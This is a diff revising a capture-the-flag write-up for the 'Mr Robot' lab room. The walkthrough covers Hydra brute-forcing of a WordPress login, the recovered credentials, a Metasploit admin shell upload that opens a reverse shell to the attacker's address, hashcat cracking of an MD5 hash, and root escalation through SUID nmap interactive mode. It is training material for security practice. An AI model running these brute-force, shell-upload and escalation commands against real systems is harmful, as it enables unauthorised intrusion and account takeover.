@@ -42,25 +42,25 @@ In the robots.txt we find the first key ($IP/key-1-of-3.txt) and a dictionary fi
 Let's download the dictionary file "fsocity.dic" and have a look:
 
 ``` sh
-wget $IP/fsocity.dic
+wget "http://$IP/fsocity.dic"
 ```
 
-The file seems to be a password list but there are a lot of redundant entries. If we want to use this to brute-force login to the word-press admin portal we should remove all duplicate entries. We can use```uniq``` for this but uniq expects a sorted list so we run the following:
+The file contains many duplicate entries. `uniq` removes adjacent duplicates only; `sort -u` removes duplicates throughout the list:
 
 ``` sh
-sort fsocity.dic | uniq > uniqfsocity.dic
+sort -u fsocity.dic > uniqfsocity.dic
 ```
 
-We can use hydra to brute-force http-post-form on the wordpress login page to find out the username. In case we get a "Invalid" the attempt failed.
+Verify the login endpoint (`/wp-login.php` here) and the exact failed-login messages before using Hydra. "Invalid" identifies an invalid username in the recorded response; a different response is only a candidate username, not a successful login.
 
 ``` sh
-hydra -L uniqfsocity.dic -p something $IP http-post-form "/wp-login/:log=^USER^&pwd=^PASS^&wp-submit=Log+In:F=Invalid"
+hydra -L uniqfsocity.dic -p something "$IP" http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In:F=Invalid"
 ```
 
 We find out the username "Elliot" is valid and abort hydra. Now let's use the same dictionary again to brute-force the password of Elliot. If a correct user logs in with an invalid password we can use "incorrect" as false trigger.
 
 ``` sh
-hydra -l Elliot -P uniqfsocity.dic -t 64 $IP http-post-form "/wp-login/:log=^USER^&pwd=^PASS^&wp-submit=Log+In:F=incorrect."
+hydra -l Elliot -P uniqfsocity.dic "$IP" http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In:F=incorrect."
 ```
 
 This unfortunately takes some time but after a while we get the correct password for Elliot: ER28-0652
@@ -70,46 +70,33 @@ With access to the wordpress backend we can start Metasploit to exploit wordpres
 ``` sh
 msfdb init
 msfconsole
+```
+
+In the Metasploit console (substitute the current target and VPN addresses):
+
+``` text
 db_nmap -sV 10.10.236.216
 search wp
 use exploit/unix/webapp/wp_admin_shell_upload
 show options
 set PASSWORD ER28-0652
 set USERNAME Elliot
-set RHOST 10.10.236.216
+set RHOSTS 10.10.236.216
+set TARGETURI /
 set LHOST 10.9.193.173
 set LPORT 6666
 show options
 exploit
 ```
 
-Unfortunantly I get an error running this saying wordpress is not available.
-After seaching the web I find out possibly we can just ignore those errors in the used script. So lets open the script and comment out what stops the script and see what happens:
+The original attempt reported that WordPress was unavailable. Do not edit the installed module or comment out its `fail_with` checks: authentication and upload failures must remain visible. First verify `RHOSTS`, `RPORT`, `SSL`, `TARGETURI` and the credentials against the actual installation.
 
-``` sh
-locate wp_admin_shell_upload  
-sudo nano /usr/share/metasploit-framework/modules/exploits/unix/webapp/wp_admin_shell_upload.rb # comment out def exploit -> #fail_with
-```
+The [current WordPress helper](https://github.com/rapid7/metasploit-framework/blob/master/lib/msf/core/exploit/remote/http/wordpress/base.rb) supports the advanced `WPCHECK` option. If WordPress is confirmed reachable but only its fingerprint check fails, `set WPCHECK false` skips that check. It does **not** bypass failed authentication or plugin upload. Investigate those errors rather than suppressing them.
 
-and run the exploit once more:
-
-``` sh
-reload
-exploit
-```
-
-I now get a new error so i just comment out all "fail_with" after "def exploit" and re-run the exploit once more:
-
-``` sh
-reload
-show options
-exploit
-```
-
-Finally the exploit works and we have a reverse shell :)
+The following transcript records a later successful session; it does not establish which original check failed:
 Now let's look around:
 
-``` sh
+``` txt
 meterpreter > ls
 Listing: /home/robot
 ====================
@@ -122,14 +109,14 @@ Mode              Size  Type  Last modified              Name
 
 We see key 2 "key-2-of-3.txt" but can't access it. However, we can access "password.raw-md5":
 
-``` sh
+``` txt
 cat password.raw-md5
 robot:c3fcd3d76192e4007dfb496cca67e13b
 ```
 
-This looks like the hashed password of user "robot". Let's find out what hash type is used by running```hash-identifier```.
+This looks like robot's password hash. `hash-identifier` offers candidates, not proof of the algorithm: 32 hexadecimal characters can represent several formats. The `password.raw-md5` filename and recovered password support raw MD5 here.
 
-``` sh
+``` txt
 hash-identifier c3fcd3d76192e4007dfb496cca67e13b
 
 Possible Hashs:
@@ -140,8 +127,12 @@ Possible Hashs:
 Let's crack the MD5 hash with```hashcat``` using the rockyou password list.
 
 ``` sh
-hashcat -m0 --force c3fcd3d76192e4007dfb496cca67e13b /home/0xfab1/rockyou.txt
+hashcat -m 0 c3fcd3d76192e4007dfb496cca67e13b /usr/share/wordlists/rockyou.txt
+```
 
+Historical output:
+
+``` txt
 Host memory required for this attack: 65 MB
 
 Dictionary cache built:
@@ -171,7 +162,7 @@ Candidates.#1....: hockey5 -> loser69
 The password for robot is abcdefghijklmnopqrstuvwxyz.
 So back to the reverse shell and lets login as user "robot":
 
-``` sh
+``` txt
 meterpreter > shell
 Process 2226 created.
 Channel 4 created.
@@ -190,7 +181,11 @@ Now as robot let us have a look at what we are allowed to do:
 
 ``` sh
 find / -user root -perm -4000 2>/dev/null
+```
 
+Recorded results:
+
+``` txt
 /bin/ping
 /bin/umount
 /bin/mount
@@ -210,11 +205,15 @@ find / -user root -perm -4000 2>/dev/null
 /usr/lib/pt_chown
 ```
 
-We can exploit nmap (/usr/local/bin/nmap) with a vulnerability in the interactive mode since nmap is running with root privileges but we can trigger it as user robot:
+The room's SUID binary `/usr/local/bin/nmap` is the historical version 3.81, which supports interactive shell commands. Modern Nmap no longer has this mode. Invoke that exact room binary from robot's shell:
 
 ``` sh
-nmap --interactive
+/usr/local/bin/nmap --interactive
+```
 
+Historical interactive session:
+
+``` txt
 Starting nmap V. 3.81 ( http://www.insecure.org/nmap/ )
 Welcome to Interactive Mode -- press h <enter> for help
 nmap> !sh
